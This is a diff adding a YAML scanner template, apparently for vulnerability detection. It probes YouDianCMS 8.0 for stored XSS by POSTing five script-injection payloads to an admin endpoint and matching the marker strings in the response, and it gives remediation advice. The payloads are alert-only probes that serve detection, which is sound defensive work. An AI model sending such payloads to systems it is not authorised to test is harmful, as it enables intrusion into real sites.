@@ -1,0 +1,82 @@
+Id:
+VulnIde: 'vuln-Tss-20927'
+Name: 'YouDianCMS 8.0 Storeage XSS（同结构参数变体合并 x5）'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: POST
+    Url: '/index.php/Admin/wx/saveSubscribeReply?q=$payload'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Payloads:
+      - '"><script>alert(tsss00082)</script>'
+      - '"><script>alert(tssss0008)</script>'
+      - '"><script>alert(tsss00092)</script>'
+      - '"><script>alert(tssss0010)</script>'
+      - '"><script>alert(tsss00112)</script>'
+    PayloadVar: payload
+    Remark: '同 URL 结构多参数变体合并（5 个 payload 枚举，命中即停）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      tsss00082
+      tssss0008
+      tsss00092
+      tssss0010
+      tsss00112
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-79'
+CvssScore: '6.1'
+CvssVector: ""
+AffectedProducts: '多参数变体合并模板（成员见合并报告）'
+Description: |-
+  【合并说明】本模板由 5 个"同请求结构、不同参数值"的语料模板合并而来，共用请求路径 /index.php/Admin/wx/saveSubscribeReply，参数值差异以 Payloads 枚举（$payload 变量）多轮请求，命中即停。
+  【原始成员】
+  - vuln-Tss-0008-2-2.yaml | YouDianCMS 8.0 Storeage XSS
+  - vuln-Tss-0008-2.yaml | YouDianCMS 8.0 Storeage XSS
+  - vuln-Tss-0009-2.yaml | YouDianCMS 8.0 Storeage XSS
+  - vuln-Tss-0010-2.yaml | YouDianCMS 8.0 Storeage XSS
+  - vuln-Tss-0011-2-2.yaml | YouDianCMS 8.0 Storeage XSS
+  
+  【语料来源】xsssql 合并优化（合并报告见 merge_report.json）
+Solution: |-
+  对所有输出做 HTML 上下文编码；对富文本用白名单过滤；配置 CSP 降低 XSS 影响。
+AddTime: 2026-11-15T00:00:00+08:00
+References: |-
+  http://0-sec.org/index.php/Admin/Wx/subscribereply/l/en/random/1560696407129
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: YouDianCMS 8.0 Storeage XSS（同结构参数变体合并 x5）
+    Description: |
+      【合并说明】本模板由 5 个"同请求结构、不同参数值"的语料模板合并而来，共用请求路径 /index.php/Admin/wx/saveSubscribeReply，参数值差异以 Payloads 枚举（$payload 变量）多轮请求，命中即停。
+      【原始成员】
+      - vuln-Tss-0008-2-2.yaml | YouDianCMS 8.0 Storeage XSS
+      - vuln-Tss-0008-2.yaml | YouDianCMS 8.0 Storeage XSS
+      - vuln-Tss-0009-2.yaml | YouDianCMS 8.0 Storeage XSS
+      - vuln-Tss-0010-2.yaml | YouDianCMS 8.0 Storeage XSS
+      - vuln-Tss-0011-2-2.yaml | YouDianCMS 8.0 Storeage XSS
+      
+      【语料来源】xsssql 合并优化（合并报告见 merge_report.json）
+      【判定依据】响应体命中 MatchRules 特征组合（见判定规则留痕）即判定存在漏洞。
+    Solution: |
+      对所有输出做 HTML 上下文编码；对富文本用白名单过滤；配置 CSP 降低 XSS 影响。
+    AffectedProducts: 多参数变体合并模板
+  en:
+    Name: Merged parameter-variant template (x5)
+    Description: |
+      Merged from 5 corpus templates sharing the same request structure with different parameter values; parameter differences are enumerated via Payloads ($payload), stop on hit.
+    Solution: |
+      Upgrade and harden the affected component.
+    AffectedProducts: ""
